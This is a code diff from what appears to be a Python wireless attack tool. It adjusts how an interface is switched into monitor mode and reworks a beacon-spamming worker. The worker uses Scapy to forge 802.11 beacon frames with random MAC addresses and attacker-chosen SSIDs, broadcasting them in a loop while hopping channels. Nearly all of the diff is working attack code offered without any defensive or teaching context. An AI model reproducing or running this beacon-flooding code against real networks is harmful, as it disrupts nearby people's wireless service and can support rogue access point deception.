@@ -61,22 +61,22 @@ def get_available_interface(preferred: str = None, task_name: str = "TASK") -> s
     return preferred or ifaces[0]
 
 def set_monitor_mode(iface: str) -> bool:
-    
     try:
-        subprocess.run(["sudo", "ip",  "link", "set", iface, "down"],  check=True, capture_output=True)
-        subprocess.run(["sudo", "iw",  "dev",  iface, "set", "type", "monitor"], check=True, capture_output=True)
-        subprocess.run(["sudo", "ip",  "link", "set", iface, "up"],    check=True, capture_output=True)
+        subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "no"], capture_output=True)
+        subprocess.run(["sudo", "ip",  "link", "set", iface, "down"],  capture_output=True)
+        subprocess.run(["sudo", "iw",  "dev",  iface, "set", "type", "monitor"], capture_output=True)
+        subprocess.run(["sudo", "ip",  "link", "set", iface, "up"],    capture_output=True)
         return True
-    except subprocess.CalledProcessError as e:
-        _state["last_error"] = f"Monitor mode failed on {iface}: {e.stderr.decode()}"
+    except Exception as e:
+        _state["last_error"] = f"Monitor mode failed on {iface}: {e}"
         return False
 
 def set_managed_mode(iface: str):
-    
     try:
         subprocess.run(["sudo", "ip",  "link", "set", iface, "down"],  capture_output=True)
         subprocess.run(["sudo", "iw",  "dev",  iface, "set", "type", "managed"], capture_output=True)
         subprocess.run(["sudo", "ip",  "link", "set", iface, "up"],    capture_output=True)
+        subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "yes"], capture_output=True)
     except Exception:
         pass
 
@@ -286,16 +286,24 @@ def _beacon_worker(iface: str, ssids: list):
             for ssid in ssids:
                 if not _state["beacon_spamming"]:
                     break
-                mac = "02:%02x:%02x:%02x:%02x:%02x" % tuple(random.randint(0, 255) for _ in range(5))
-                pkt = (RadioTap() /
-                       Dot11(type=0, subtype=8, addr1="ff:ff:ff:ff:ff:ff", addr2=mac, addr3=mac) /
-                       Dot11Beacon(cap="ESS+privacy") /
-                       Dot11Elt(ID="SSID", info=ssid) /
-                       Dot11Elt(ID="Rates", info=b"\x82\x84\x8b\x96\x0c\x12\x18\x24") /
-                       Dot11Elt(ID="DSset", info=bytes([random.randint(1, 13)])))
-                sendp(pkt, iface=iface, verbose=False)
-                _state["packets_sent"] += 1
-                time.sleep(0.05)
+                try:
+                    mac = "02:%02x:%02x:%02x:%02x:%02x" % tuple(random.randint(0, 255) for _ in range(5))
+                    ssid_bytes = ssid.encode('utf-8') if isinstance(ssid, str) else ssid
+                    ch = random.randint(1, 11)
+                    set_channel(iface, ch)
+                    pkt = (RadioTap() /
+                           Dot11(type=0, subtype=8, addr1="ff:ff:ff:ff:ff:ff", addr2=mac, addr3=mac) /
+                           Dot11Beacon(cap="ESS+privacy") /
+                           Dot11Elt(ID="SSID", info=ssid_bytes) /
+                           Dot11Elt(ID="Rates", info=b"\x82\x84\x8b\x96\x0c\x12\x18\x24") /
+                           Dot11Elt(ID="DSset", info=bytes([ch])))
+                    sendp(pkt, iface=iface, verbose=False)
+                    _state["packets_sent"] += 1
+                except Exception as packet_err:
+                    _state["last_error"] = str(packet_err)
+                time.sleep(0.04)
+    except Exception as e:
+        _state["last_error"] = str(e)
     finally:
         set_managed_mode(iface)
         _interface_busy.pop(iface, None)
